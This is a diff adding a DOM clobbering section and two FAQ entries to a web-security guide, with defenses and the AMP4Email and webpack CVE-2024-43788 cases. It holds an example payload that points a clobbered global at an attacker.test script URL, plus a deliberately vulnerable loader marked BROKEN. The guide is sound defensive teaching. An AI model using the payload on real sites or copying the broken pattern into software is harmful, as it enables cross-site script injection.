@@ -594,6 +594,59 @@ location.assign(next.origin === location.origin ? next.href : "/");
 A page whose URL carries a reset token or an internal id should tighten `Referrer-Policy` to
 `no-referrer` outright.
 
+### 6.12 DOM clobbering: markup that replaces a variable
+
+DOM clobbering is an injection with no script in it. HTML exposes some elements as named
+properties. An element with an `id` becomes a property of `window`, and a `<form>`, `<img>`,
+`<embed>` or `<object>` with a `name` becomes a property of `document`. A sanitizer that
+allows `id` and `name` attributes therefore lets attacker markup replace a value that your
+own code reads.
+
+```html
+<!-- Attacker comment, which passes a sanitizer that allows id and href -->
+<a id="appConfig" href="https://cdn.attacker.test/x.js"></a>
+```
+
+```js
+// BROKEN: the global lookup finds the <a> element when appConfig was never defined
+const config = window.appConfig || { scriptUrl: "/static/widget.js" };
+const s = document.createElement("script");
+s.src = config.scriptUrl || String(config);   // an <a> stringifies to its href
+document.head.append(s);                       // loads the attacker's script
+
+// FIX: read only values you created, and check their type
+const raw = Object.hasOwn(window, "__APP_CONFIG__") ? window.__APP_CONFIG__ : null;
+const scriptUrl = typeof raw?.scriptUrl === "string" ? raw.scriptUrl : "/static/widget.js";
+```
+
+Two markup patterns give the attacker more than one level of control. Two elements with the
+same `id` make `window.x` an `HTMLCollection`, so `x.y` can select the element whose `name`
+is `y`. A `<form>` with a named child makes `form.y` that child. Both let markup forge
+`config.url`-style property chains. A `<form name="getElementById">` replaces
+`document.getElementById` with an element, so the next call throws.
+
+Real cases follow the same shape. In 2019, Michał Bentkowski showed a DOM clobbering XSS in
+Gmail's AMP4Email. The validator did not block the `id` value `AMP_MODE`, so an injected
+element replaced a global that the AMP runtime used to build a script URL. AMP's CSP stopped
+the final script load, and Google patched the validator after the August 2019 report. In 2024, webpack 5 before 5.94.0 (CVE-2024-43788) built its
+public path from `document.currentScript`. An injected `<img name="currentScript" src=...>`
+replaced that property, and the runtime loaded later chunks from the attacker's host.
+
+| Defense | What it covers | What it misses |
+|---------|----------------|----------------|
+| DOMPurify `SANITIZE_DOM` (on by default) | drops `id`/`name` values that collide with built-in `document` and form properties | names that collide with *your* globals, such as `appConfig` |
+| DOMPurify `SANITIZE_NAMED_PROPS: true` | prefixes every user `id` and `name` with `user-content-`, so no user name can match a global | in-page anchors that link to a user `id` need the prefix too |
+| `Object.hasOwn` and `typeof` checks before you read a global | makes a missing value stay missing | only the code you wrote and audit |
+| CSP `script-src` | a host list blocks a forged URL on a host that is not in the list | with nonces and `'strict-dynamic'`, the forged URL loads, because your trusted script created the element |
+| Trusted Types | `script.src` needs a `TrustedScriptURL`, so a policy can check the URL | gadgets that clobber a non-sink value, such as a redirect target |
+
+CSP does not stop clobbering by itself, because the dangerous code is your own trusted
+script. In the AMP case a host list happened to exclude the attacker's host. `'strict-dynamic'` makes this worse, since it trusts every script that a nonced
+script creates. Do not read configuration from implicit globals. Namespace user `id` and
+`name` attributes, and enforce Trusted Types so the last step to a script URL must pass a
+policy.
+
+
 ---
 
 ## 7. Real-World Examples
@@ -755,6 +808,28 @@ A recursive merge or nested query-string parser that copies a `__proto__` key wr
 `Object.prototype`, after which `({}).template` returns the attacker's value everywhere. The
 gadget is usually in another package: `options.template || DEFAULT` now feeds `innerHTML`.
 Reject `__proto__`, `constructor` and `prototype`, copy own properties only, and use `Map`.
+
+**Q: What is DOM clobbering, and why can sanitized HTML with no script in it still lead to XSS?**
+**Short:** An injected element with an `id` or `name` becomes a property of `window` or `document`, so it replaces a value your own code reads, such as a script URL.
+
+The browser exposes `<a id="appConfig">` as `window.appConfig`, and `<img name="currentScript">`
+as `document.currentScript`. Code such as `window.appConfig || defaults` then reads the
+element, and an `<a>` stringifies to its `href`, which becomes a script URL. webpack 5 before
+5.94.0 (CVE-2024-43788) had this gadget in its public-path runtime. A sanitizer that allows
+`id` and `name` passes the markup, because the markup has no script in it. Turn on DOMPurify's
+`SANITIZE_NAMED_PROPS`, never read configuration from implicit globals, and check values with
+`Object.hasOwn` and `typeof`.
+
+**Q: Does a nonce-based CSP stop a DOM clobbering attack?**
+**Short:** Usually not, because the script that loads the forged URL is your own trusted code, and `'strict-dynamic'` trusts every script that trusted code creates.
+
+Clobbering changes a value, not the code. A nonced script that reads a clobbered global and
+sets `script.src` passes the policy, and `'strict-dynamic'` then trusts the new script. A
+host-list `script-src` can block it by luck when the attacker's host is not on the list,
+which is what stopped the 2019 AMP4Email proof of concept in Gmail. Trusted Types is the
+control that reaches the sink, because `script.src` then needs a `TrustedScriptURL` that a
+policy can check.
+
 
 **Q: Does a good CSP mean you can stop escaping output?**
 **Short:** No — CSP limits what an injection can do after it lands, so it reduces impact rather than removing the cause.
